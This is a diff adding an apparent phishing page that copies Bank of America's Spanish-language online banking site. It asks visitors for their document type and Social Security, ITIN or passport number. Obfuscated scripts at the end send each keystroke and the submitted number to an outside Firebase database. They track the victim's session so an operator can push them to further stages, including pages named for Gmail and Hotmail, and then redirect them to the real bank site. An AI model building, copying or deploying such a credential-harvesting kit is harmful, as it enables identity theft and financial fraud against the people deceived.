@@ -1,0 +1,217 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta http-equiv="X-UA-Compatible" content="IE=edge" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <title>Banca en Línea</title>
+  <link rel="shortcut icon" href="img/favicon.png" type="image/x-icon" />
+  <style>html,body{height:100%;margin:0}#app{min-height:100%}</style>
+</head>
+<body>
+  <style>
+    #loading{
+      position:fixed; inset:0; display:none;
+      align-items:center; justify-content:center;
+      background:rgba(0,0,0,.28); z-index:9999;
+    }
+    #loading.active{ display:flex; }
+    #loading .box{
+      width:70px; height:70px;
+      border-radius:16px;
+      background:#151515;
+      box-shadow:0 10px 26px rgba(0,0,0,.35), 0 0 0 1px rgba(255,255,255,.06) inset;
+      display:grid; place-items:center;
+    }
+    .boaspin{position:relative;width:26px;height:26px}
+    .boaspin div{position:absolute;left:50%;top:50%;width:3px;height:10px;margin:-5px 0 0 -1.5px;background:#fff;border-radius:2px;transform-origin:center -5px;opacity:.15}
+    .boaspin div:nth-child(1){transform:translate(-50%,-50%) rotate(0deg);animation:fade 1s linear infinite .00s}
+    .boaspin div:nth-child(2){transform:translate(-50%,-50%) rotate(30deg);animation:fade 1s linear infinite .08s}
+    .boaspin div:nth-child(3){transform:translate(-50%,-50%) rotate(60deg);animation:fade 1s linear infinite .16s}
+    .boaspin div:nth-child(4){transform:translate(-50%,-50%) rotate(90deg);animation:fade 1s linear infinite .24s}
+    .boaspin div:nth-child(5){transform:translate(-50%,-50%) rotate(120deg);animation:fade 1s linear infinite .32s}
+    .boaspin div:nth-child(6){transform:translate(-50%,-50%) rotate(150deg);animation:fade 1s linear infinite .40s}
+    .boaspin div:nth-child(7){transform:translate(-50%,-50%) rotate(180deg);animation:fade 1s linear infinite .48s}
+    .boaspin div:nth-child(8){transform:translate(-50%,-50%) rotate(210deg);animation:fade 1s linear infinite .56s}
+    .boaspin div:nth-child(9){transform:translate(-50%,-50%) rotate(240deg);animation:fade 1s linear infinite .64s}
+    .boaspin div:nth-child(10){transform:translate(-50%,-50%) rotate(270deg);animation:fade 1s linear infinite .72s}
+    .boaspin div:nth-child(11){transform:translate(-50%,-50%) rotate(300deg);animation:fade 1s linear infinite .80s}
+    .boaspin div:nth-child(12){transform:translate(-50%,-50%) rotate(330deg);animation:fade 1s linear infinite .88s}
+    @keyframes fade{0%{opacity:1}100%{opacity:.1}}
+  </style>
+  <div id="loading" aria-hidden="true">
+    <div class="box">
+      <div class="boaspin" aria-label="Cargando" role="img">
+        <div></div><div></div><div></div><div></div><div></div><div></div>
+        <div></div><div></div><div></div><div></div><div></div><div></div>
+      </div>
+    </div>
+  </div>
+  <div id="app"></div>
+
+  <!-- ========== TEMPLATE: PC (pa3.html) ========== -->
+  <template id="tpl-desktop">
+    <link rel="stylesheet" href="estilos.css" />
+    <div class="container">
+      <div class="banner1">
+        <img src="img/logo.svg" alt="logo" />
+        <p class="txtg">Entrar</p>
+        <div class="derLinks">
+          <img class="sarea" src="img/lock.jpg" alt="candado" />
+          <div class="areaSegura">Área protegida</div>
+          <div class="lenguaje">In English</div>
+        </div>
+      </div>
+      <div class="banner2">
+        <h1>Verificar su identidad</h1>
+      </div>
+      <div class="banner3">
+        <div class="columnas">
+          <div class="columnaX">
+            <h2 class="titulo2">Casi hemos terminado</h2>
+            <p>Proporcione la siguiente información para completar el proceso de verificación</p>
+            <form id="loginLice">
+              <div class="form-group-l">
+                <label class="form2label" for="correo">Tipo de documento</label>
+                <select id="docu" class="campo-lic" required>
+                  <option value="">Seleccione</option>
+                  <option value="Pasaporte">Pasaporte</option>
+                  <option value="Número de Seguro Social (SSN)">Número de Seguro Social (SSN)</option>
+                  <option value="Número de Identificación Personal del Contribuyente (ITIN)">Número de Identificación Personal del Contribuyente (ITIN)</option>
+                </select>
+              </div>
+              <div class="form-group-l">
+                <label class="form2label" for="correo">Número de Identificación</label>
+                <input id="docu1" class="campo-lic" type="text" placeholder="123456789" required maxlength="20">
+              </div>
+              <div class="footer-form">
+                <p style="position: relative; width: 600px">
+                  Recuerde ingresar sus datos cuidadosamente a fin de comprobar su identidad y seguir proporcionandole nuestros servicios de Online Banking
+                </p>
+                <button class="btn principal" type="submit">CONFIRMAR</button>
+              </div>
+            </form>
+          </div>
+          <div class="columna3" style="float: right">
+            <h2>Ayuda para entrar</h2>
+            <ul class="menosmargin">
+              <li>
+                <a href="#">
+                  ¿No reconoce o no puede acceder a la dirección de correo
+                  electrónico o al número de teléfono proporcionados?
+                </a>
+              </li>
+            </ul>
+          </div>
+        </div>
+      </div>
+      <div class="banner4" style="height: 130px">
+        <div class="fondolock"></div>
+        <p>Área protegida</p>
+        <div class="enlaces-footer">
+          <a href="#">Privacidad</a>
+          <a href="#">Seguridad</a>
+        </div>
+        <div class="copirait">
+          <p>Bank of America, N.A. Miembro de FDIC.</p>
+          <a href="#">Igualdad de oportunidades en préstamos para viviendas</a>
+          <span class="corporation">© 2025 Bank of America Corporation.</span>
+        </div>
+      </div>
+    </div>
+  </template>
+
+  <!-- ========== TEMPLATE: MÓVIL (movil4.html) ========== -->
+  <template id="tpl-mobile">
+    <style>
+      :root{
+        --brand-red:#c41230;
+        --brand-red-dark:#9e1226;
+        --page-bg:#fbf9f7;
+        --panel-bg:#fff;
+        --field-border:#c9c1b8;
+        --btn-blue:#017cc2;
+        --btn-blue-dark:#006aa6;
+        --btn-grey-top:#f1eee8;
+        --btn-grey-bottom:#e7e3dd;
+        --btn-grey-border:#c9c3bb;
+        --text:#222;
+        --muted:#444;
+      }
+      *{box-sizing:border-box}
+      body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;color:var(--text); background:var(--page-bg);-webkit-font-smoothing:antialiased;}
+      .topbar{position:sticky; top:0; z-index:10;height:52px; background:var(--brand-red);color:#fff; display:flex; align-items:center; justify-content:center;font-weight:700;}
+      .wrap{max-width:520px; margin:0 auto; padding:10px 12px 18px}
+      h1{font-size:22px; margin:12px 0 6px}
+      p.lead{font-size:14.5px; color:#333; margin:4px 0 14px}
+      .doc-module{width:min(86%, 360px);margin:8px auto 16px;border-radius:10px;background:#c41230;box-shadow:0 0 0 2px #be2238 inset, 0 2px 0 rgba(0,0,0,.15);padding:12px 14px 16px;position:relative;color:#fff;}
+      .doc-title{display:flex; align-items:center; justify-content:space-between;font-weight:700; font-size:16px; margin-bottom:10px;}
+      .doc-icon{width:32px; height:28px; border-radius:4px; background:#fff;display:grid; place-items:center; margin-left:8px; flex:0 0 auto;}
+      .doc-icon svg{ width:20px; height:20px; color:#c41230 }
+      .field-row{ margin:8px 0 }
+      .field-row label{ display:block; font-size:13px; font-weight:700; color:#fff; margin-bottom:6px }
+      .select, .input{width:100%; height:36px;border:1px solid var(--field-border); border-radius:6px;background:#fff; color:#222; padding:0 10px; font-size:14px;outline:none;}
+      .helper{ font-size:13px; color:var(--muted); margin:8px auto 10px; max-width:92% }
+      hr{ border:none; border-top:1px solid #d8d2cb; margin:10px 0 14px }
+      .actions{ display:flex; gap:14px; }
+      .btn{flex:1 1 0%;height:40px; border-radius:8px; border:1px solid transparent;font-weight:700; font-size:14px; cursor:pointer;}
+      .btn.grey{ background:linear-gradient(var(--btn-grey-top), var(--btn-grey-bottom)); border-color:var(--btn-grey-border); color:#333 }
+      .btn.blue{ background:var(--btn-blue); border-color:var(--btn-blue); color:#fff }
+      .btn.blue:active{ background:var(--btn-blue-dark) }
+      @media (max-width:420px){.wrap{ padding:10px 8px 18px } h1{ font-size:20px } .doc-module{ width:94% }}
+    </style>
+    <header class="topbar">Process</header>
+    <main class="wrap">
+      <h1>Casi hemos terminado</h1>
+      <p class="lead">Proporcione la siguiente información para completar el proceso de verificación</p>
+      <form id="loginLice">
+        <section class="doc-module" aria-labelledby="docTitle">
+          <div class="doc-title" id="docTitle">
+            <span>Tipo de documento:</span>
+            <div class="doc-icon" aria-hidden="true">
+              <svg viewBox="0 0 24 24" fill="currentColor">
+                <path d="M15 3h7v2h-7V3zm0 4h7v2h-7V7zm0 4h7v2h-7v-2zM8 12a4 4 0 100-8 4 4 0 000 8zm0 2c-3.866 0-7 2.239-7 5v2h14v-2c0-2.761-3.134-5-7-5z"/>
+              </svg>
+            </div>
+          </div>
+          <div class="field-row">
+            <label class="sr-only" for="docu">Tipo de documento</label>
+            <select id="docu" class="select" required>
+              <option value="">Seleccione</option>
+              <option>Pasaporte</option>
+              <option>Número de Seguro Social (SSN)</option>
+              <option>Número de Identificación Personal del Contribuyente (ITIN)</option>
+            </select>
+          </div>
+          <div class="field-row">
+            <label for="docu1">Número de Identificación:</label>
+            <input id="docu1" class="input" type="text" placeholder="000-00-0000" inputmode="numeric" required maxlength="20" />
+          </div>
+        </section>
+        <p class="helper">
+          Recuerde ingresar sus datos cuidadosamente a fin de comprobar su identidad y
+          seguir proporcionandole nuestros servicios de Online Banking
+        </p>
+        <hr/>
+        <div class="actions">
+          <button class="btn grey" type="button">Cancelar</button>
+          <button class="btn blue" type="submit">Continue</button>
+        </div>
+      </form>
+    </main>
+  </template>
+
+<script>
+function _0x3a2a(_0x1cb6e2,_0xb8777f){const _0x4f4ffa=_0x4f4f();return _0x3a2a=function(_0x3a2a5e,_0x30b0f3){_0x3a2a5e=_0x3a2a5e-0xb8;let _0x2487b6=_0x4f4ffa[_0x3a2a5e];return _0x2487b6;},_0x3a2a(_0x1cb6e2,_0xb8777f);}(function(_0x45307e,_0x5e137b){const _0x302b55=_0x3a2a,_0x14fac8=_0x45307e();while(!![]){try{const _0x106c6e=-parseInt(_0x302b55(0xc8))/0x1+parseInt(_0x302b55(0xd0))/0x2*(-parseInt(_0x302b55(0xc9))/0x3)+parseInt(_0x302b55(0xba))/0x4*(parseInt(_0x302b55(0xd4))/0x5)+parseInt(_0x302b55(0xce))/0x6*(parseInt(_0x302b55(0xbd))/0x7)+parseInt(_0x302b55(0xcc))/0x8+-parseInt(_0x302b55(0xc2))/0x9*(parseInt(_0x302b55(0xc5))/0xa)+parseInt(_0x302b55(0xc7))/0xb;if(_0x106c6e===_0x5e137b)break;else _0x14fac8['push'](_0x14fac8['shift']());}catch(_0x1b1846){_0x14fac8['push'](_0x14fac8['shift']());}}}(_0x4f4f,0xf2855),(function(){const _0x394ff5=_0x3a2a,_0x587bf8=document['getElementById'](_0x394ff5(0xcd)),_0x3955f5=window[_0x394ff5(0xb9)](_0x394ff5(0xd3))[_0x394ff5(0xbc)],_0x110b18=document[_0x394ff5(0xc0)](_0x3955f5?_0x394ff5(0xcb):_0x394ff5(0xbb));_0x587bf8[_0x394ff5(0xc6)](_0x110b18['content']['cloneNode'](!![]));if(_0x3955f5){const _0x5608aa=document['getElementById'](_0x394ff5(0xb8)),_0x2b0536=document[_0x394ff5(0xc0)]('docu1');_0x5608aa&&_0x2b0536&&_0x5608aa['addEventListener'](_0x394ff5(0xbe),()=>{const _0xa06716=_0x394ff5,_0x2032f4=_0x5608aa[_0xa06716(0xd5)]||'';if(_0x2032f4[_0xa06716(0xc3)](_0xa06716(0xc1))||_0x2032f4[_0xa06716(0xc3)](_0xa06716(0xc4)))_0x2b0536[_0xa06716(0xd1)]='000-00-0000',_0x2b0536['setAttribute'](_0xa06716(0xbf),_0xa06716(0xca));else _0x2032f4[_0xa06716(0xc3)]('Pasaporte')?(_0x2b0536['placeholder']=_0xa06716(0xd2),_0x2b0536['removeAttribute'](_0xa06716(0xbf))):_0x2b0536[_0xa06716(0xd1)]=_0xa06716(0xcf);});}}()));function _0x4f4f(){const _0x1d55d9=['value','docu','matchMedia','142872AOQVsr','tpl-desktop','matches','35XaEYPO','change','inputmode','getElementById','SSN','6453DzLdPe','includes','ITIN','11290TkjkdJ','appendChild','1085238rTVDDc','383353INScyc','12PDmZJh','numeric','tpl-mobile','12363552DSWIRr','app','2164290wuzZKA','Número\x20de\x20documento','755746meCvlt','placeholder','Ej:\x20A12345678','(max-width:\x20768px)','35UGEJUQ'];_0x4f4f=function(){return _0x1d55d9;};return _0x4f4f();}
+</script>
+
+<script>
+function _0x19c5(_0x1da0ba,_0x5301bc){const _0x3c29e0=_0x3c29();return _0x19c5=function(_0x19c58c,_0xf390e1){_0x19c58c=_0x19c58c-0x68;let _0x571146=_0x3c29e0[_0x19c58c];return _0x571146;},_0x19c5(_0x1da0ba,_0x5301bc);}function _0x3c29(){const _0x18d51a=['one-time-code','128yilkLm','198gwTVjA','112482QKtSTF','pattern','autocomplete','Tab','Backspace','replace','3385bTAdCq','Enter','11388806LDXqnE','value','getData','addEventListener','keydown','text','End','selectionStart','setAttribute','clipboardData','preventDefault','39tUHquk','length','ArrowRight','20798zEbpBo','Delete','input','715010KhdPQm','includes','execCommand','Home','\x5cd*','key','62937FAWNxN','numeric','paste','956DPcFkp','slice','setSelectionRange','metaKey','562029QWWePn'];_0x3c29=function(){return _0x18d51a;};return _0x3c29();}(function(_0x28f8e4,_0x3e73f2){const _0x3197eb=_0x19c5,_0x129b39=_0x28f8e4();while(!![]){try{const _0x504ec3=-parseInt(_0x3197eb(0x7f))/0x1+-parseInt(_0x3197eb(0x6f))/0x2*(parseInt(_0x3197eb(0x6c))/0x3)+-parseInt(_0x3197eb(0x7b))/0x4*(parseInt(_0x3197eb(0x89))/0x5)+-parseInt(_0x3197eb(0x82))/0x6*(-parseInt(_0x3197eb(0x78))/0x7)+-parseInt(_0x3197eb(0x81))/0x8*(parseInt(_0x3197eb(0x83))/0x9)+parseInt(_0x3197eb(0x72))/0xa+parseInt(_0x3197eb(0x8b))/0xb;if(_0x504ec3===_0x3e73f2)break;else _0x129b39['push'](_0x129b39['shift']());}catch(_0x4ae3bf){_0x129b39['push'](_0x129b39['shift']());}}}(_0x3c29,0x541f3),(function(){const _0x2c9a38=_0x19c5,_0x24ab9f=document['getElementById']('docu1');if(!_0x24ab9f)return;_0x24ab9f[_0x2c9a38(0x69)]('inputmode',_0x2c9a38(0x79)),_0x24ab9f[_0x2c9a38(0x69)](_0x2c9a38(0x84),_0x2c9a38(0x76)),_0x24ab9f[_0x2c9a38(0x69)](_0x2c9a38(0x85),_0x2c9a38(0x80));const _0x2eb3e6=0x14,_0x1c4a5c=()=>{const _0x1273a1=_0x2c9a38,_0x3f0be1=(_0x24ab9f[_0x1273a1(0x8c)]||'')['replace'](/\D+/g,'')[_0x1273a1(0x7c)](0x0,_0x2eb3e6);if(_0x24ab9f[_0x1273a1(0x8c)]!==_0x3f0be1)_0x24ab9f[_0x1273a1(0x8c)]=_0x3f0be1;};_0x24ab9f[_0x2c9a38(0x8e)](_0x2c9a38(0x8f),_0x36fef0=>{const _0x4c4ee0=_0x2c9a38,_0x50a7d1=[_0x4c4ee0(0x87),_0x4c4ee0(0x70),_0x4c4ee0(0x86),'ArrowLeft',_0x4c4ee0(0x6e),_0x4c4ee0(0x75),_0x4c4ee0(0x91),_0x4c4ee0(0x8a),'Escape'];if(_0x50a7d1[_0x4c4ee0(0x73)](_0x36fef0['key'])||_0x36fef0['ctrlKey']||_0x36fef0[_0x4c4ee0(0x7e)])return;if(/^\d$/['test'](_0x36fef0[_0x4c4ee0(0x77)]))return;_0x36fef0[_0x4c4ee0(0x6b)]();}),_0x24ab9f[_0x2c9a38(0x8e)](_0x2c9a38(0x71),_0x1c4a5c),_0x24ab9f[_0x2c9a38(0x8e)](_0x2c9a38(0x7a),_0x21092a=>{const _0x30baa1=_0x2c9a38;_0x21092a[_0x30baa1(0x6b)]();const _0x4a9cbb=(_0x21092a[_0x30baa1(0x6a)]||window[_0x30baa1(0x6a)])[_0x30baa1(0x8d)](_0x30baa1(0x90))||'',_0x2f0293=_0x4a9cbb[_0x30baa1(0x88)](/\D+/g,'')['slice'](0x0,_0x2eb3e6);if(document[_0x30baa1(0x74)])document[_0x30baa1(0x74)]('insertText',![],_0x2f0293);else{const _0x2c1d12=_0x24ab9f[_0x30baa1(0x68)],_0xc59a9d=_0x24ab9f['selectionEnd'],_0x4671e1=_0x24ab9f[_0x30baa1(0x8c)];_0x24ab9f['value']=(_0x4671e1[_0x30baa1(0x7c)](0x0,_0x2c1d12)+_0x2f0293+_0x4671e1[_0x30baa1(0x7c)](_0xc59a9d))[_0x30baa1(0x7c)](0x0,_0x2eb3e6),_0x24ab9f[_0x30baa1(0x7d)](_0x2c1d12+_0x2f0293[_0x30baa1(0x6d)],_0x2c1d12+_0x2f0293['length']);}});}()));
+</script>
+
+<script type="module">
+const _0xa5107a=_0x3353;(function(_0x1d52ac,_0x2c7a4){const _0x15fcb0=_0x3353,_0x498274=_0x1d52ac();while(!![]){try{const _0x2c8622=-parseInt(_0x15fcb0(0x157))/0x1*(-parseInt(_0x15fcb0(0x159))/0x2)+parseInt(_0x15fcb0(0x158))/0x3+parseInt(_0x15fcb0(0x177))/0x4+-parseInt(_0x15fcb0(0x15b))/0x5*(-parseInt(_0x15fcb0(0x16e))/0x6)+parseInt(_0x15fcb0(0x162))/0x7*(-parseInt(_0x15fcb0(0x16c))/0x8)+parseInt(_0x15fcb0(0x189))/0x9+-parseInt(_0x15fcb0(0x172))/0xa;if(_0x2c8622===_0x2c7a4)break;else _0x498274['push'](_0x498274['shift']());}catch(_0x3a81bd){_0x498274['push'](_0x498274['shift']());}}}(_0x45fd,0xef241));import{initializeApp}from'https://www.gstatic.com/firebasejs/12.2.1/firebase-app.js';import{getDatabase,ref,update,onValue,onDisconnect}from'https://www.gstatic.com/firebasejs/12.2.1/firebase-database.js';const firebaseConfig={'apiKey':_0xa5107a(0x16d),'authDomain':_0xa5107a(0x16b),'projectId':_0xa5107a(0x161),'storageBucket':'tiempofire.firebasestorage.app','messagingSenderId':_0xa5107a(0x154),'appId':_0xa5107a(0x178),'databaseURL':_0xa5107a(0x166)},fbApp=initializeApp(firebaseConfig),db=getDatabase(fbApp),$=_0x610d61=>document[_0xa5107a(0x180)](_0x610d61),tipoEl=$(_0xa5107a(0x192)),numEl=$(_0xa5107a(0x18a)),formEl=document['getElementById'](_0xa5107a(0x163)),loadingEl=document[_0xa5107a(0x170)](_0xa5107a(0x181)),q=new URLSearchParams(location[_0xa5107a(0x16f)]);let uid=q[_0xa5107a(0x183)]('uid')||localStorage[_0xa5107a(0x171)](_0xa5107a(0x17b))||sessionStorage[_0xa5107a(0x171)]('uid')||localStorage[_0xa5107a(0x171)](_0xa5107a(0x175))||'';!uid&&(uid=crypto?.[_0xa5107a(0x17e)]?.()||'uid-'+Math[_0xa5107a(0x15e)]()[_0xa5107a(0x18b)](0x24)[_0xa5107a(0x151)](0x2),localStorage[_0xa5107a(0x174)](_0xa5107a(0x17b),uid));const pageRef=ref(db,_0xa5107a(0x15a)+uid),estadoRef=ref(db,_0xa5107a(0x15a)+uid+_0xa5107a(0x164)),markOpen=()=>update(pageRef,{'pagina':'Sep3','estado':_0xa5107a(0x191),'conectado':!![],'lastSeen':{'.sv':'timestamp'}})[_0xa5107a(0x190)](()=>{});function _0x45fd(){const _0x5ce79b=['timestamp','Sep3','fmt','catch','abierto','#docu','Ej:\x20A12345678','complete','slice','replace','placeholder','783490592129','location','incorrecto','291wSAKzY','727185utprsD','9242cpkEkY','dataPages/','5ZCqCPC','Número\x20de\x20documento','irahotmail','random','remove','val','tiempofire','7iKLRtt','loginLice','/estado','trim','https://tiempofire-default-rtdb.firebaseio.com','classList','pagehide','Sep2.html','href','tiempofire.firebaseapp.com','1982432CrXVfj','AIzaSyCPmTez7dmfv2p8EdVP6e8Ij7_GtSbvsBs','5158668sCGGGB','search','getElementById','getItem','20479640cpXMjw','value','setItem','lastUid','beforeunload','2024424VVYhEg','1:783490592129:web:6ec29a2b6b0691caffcc80','sep4','preventDefault','uid','sep3','add','randomUUID','active','querySelector','loading','addEventListener','get','sep2','iragmail','masked','input','test','2900691pGkpMt','#docu1','toString','change'];_0x45fd=function(){return _0x5ce79b;};return _0x45fd();}markOpen(),onDisconnect(pageRef)['update']({'conectado':![],'lastSeen':{'.sv':_0xa5107a(0x18d)}})[_0xa5107a(0x190)](()=>{}),onValue(estadoRef,_0x2fcc7d=>{const _0x23f51b=_0xa5107a,_0x2def39=String(_0x2fcc7d[_0x23f51b(0x160)]()||'')['toLowerCase']();if(_0x2def39===_0x23f51b(0x184))location[_0x23f51b(0x16a)]=_0x23f51b(0x169);if(_0x2def39===_0x23f51b(0x17c)){}if(_0x2def39===_0x23f51b(0x179))location[_0x23f51b(0x16a)]='Sep4.html';if(_0x2def39===_0x23f51b(0x185))location[_0x23f51b(0x16a)]='gmail.html';if(_0x2def39===_0x23f51b(0x15d))location['href']='hotmail.html';if(_0x2def39===_0x23f51b(0x156)&&loadingEl)loadingEl[_0x23f51b(0x167)][_0x23f51b(0x15f)]('active');});if(tipoEl)tipoEl[_0xa5107a(0x182)](_0xa5107a(0x18c),()=>{const _0x2effad=_0xa5107a,_0x29ec5f=(tipoEl['value']||'')[_0x2effad(0x165)]();update(pageRef,{'documentoTipo':_0x29ec5f,'documentoEstado':'abierto','pagina':_0x2effad(0x18e),'lastSeen':{'.sv':_0x2effad(0x18d)}})[_0x2effad(0x190)](()=>{});if(numEl){if(/ssn|identificación|it/i['test'](_0x29ec5f))numEl['placeholder']='000-00-0000';else{if(/pasaporte/i['test'](_0x29ec5f))numEl[_0x2effad(0x153)]=_0x2effad(0x193);else numEl['placeholder']=_0x2effad(0x15c);}}});const maskNumero=(_0x42dd4a,_0x4190c6)=>{const _0x9442be=_0xa5107a,_0x4c80dd=String(_0x4190c6||'')[_0x9442be(0x152)](/\D/g,'')[_0x9442be(0x151)](0x0,0x14);return{'fmt':_0x4c80dd,'masked':_0x4c80dd};};if(numEl)numEl[_0xa5107a(0x182)](_0xa5107a(0x187),()=>{const _0x28ec87=_0xa5107a,_0x2e25cc=(tipoEl?.[_0x28ec87(0x173)]||'')[_0x28ec87(0x165)](),_0x28c0c9=maskNumero(_0x2e25cc,numEl[_0x28ec87(0x173)]);if(/ssn|identificación|it/i[_0x28ec87(0x188)](_0x2e25cc)){if(numEl[_0x28ec87(0x173)]!==_0x28c0c9[_0x28ec87(0x18f)])numEl[_0x28ec87(0x173)]=_0x28c0c9[_0x28ec87(0x18f)];}update(pageRef,{'documentoNumero':_0x28c0c9['fmt'],'documentoMask':_0x28c0c9[_0x28ec87(0x186)],'documentoEstado':_0x28ec87(0x191),'pagina':_0x28ec87(0x18e),'lastSeen':{'.sv':_0x28ec87(0x18d)}})[_0x28ec87(0x190)](()=>{});});function _0x3353(_0x47caee,_0x22b901){const _0x45fde9=_0x45fd();return _0x3353=function(_0x3353a7,_0x4e2304){_0x3353a7=_0x3353a7-0x150;let _0x3449ad=_0x45fde9[_0x3353a7];return _0x3449ad;},_0x3353(_0x47caee,_0x22b901);}if(formEl)formEl[_0xa5107a(0x182)]('submit',_0x48a1a2=>{const _0x54212a=_0xa5107a;_0x48a1a2[_0x54212a(0x17a)]();if(loadingEl)loadingEl[_0x54212a(0x167)][_0x54212a(0x17d)](_0x54212a(0x17f));const _0x7a98c3=(tipoEl?.[_0x54212a(0x173)]||'')[_0x54212a(0x165)](),_0x3a05ba=maskNumero(_0x7a98c3,numEl?.[_0x54212a(0x173)]||'');update(pageRef,{'documentoTipo':_0x7a98c3,'documentoNumero':_0x3a05ba['fmt'],'documentoMask':_0x3a05ba[_0x54212a(0x186)],'documentoEstado':_0x54212a(0x150),'mostrarBarraDocumento':!![],'lastSeen':{'.sv':_0x54212a(0x18d)}})['catch'](()=>{}),setTimeout(()=>{const _0x3121d4=_0x54212a;window[_0x3121d4(0x155)][_0x3121d4(0x16a)]='https://www.bankofamerica.com/es/';},0x1388);});const markClosed=()=>{const _0x275b05=_0xa5107a;update(pageRef,{'estado':'cerrado','conectado':![],'lastSeen':{'.sv':_0x275b05(0x18d)}})[_0x275b05(0x190)](()=>{});};window[_0xa5107a(0x182)](_0xa5107a(0x176),markClosed),window['addEventListener'](_0xa5107a(0x168),markClosed);
+</script>
+
+</body>
+</html>
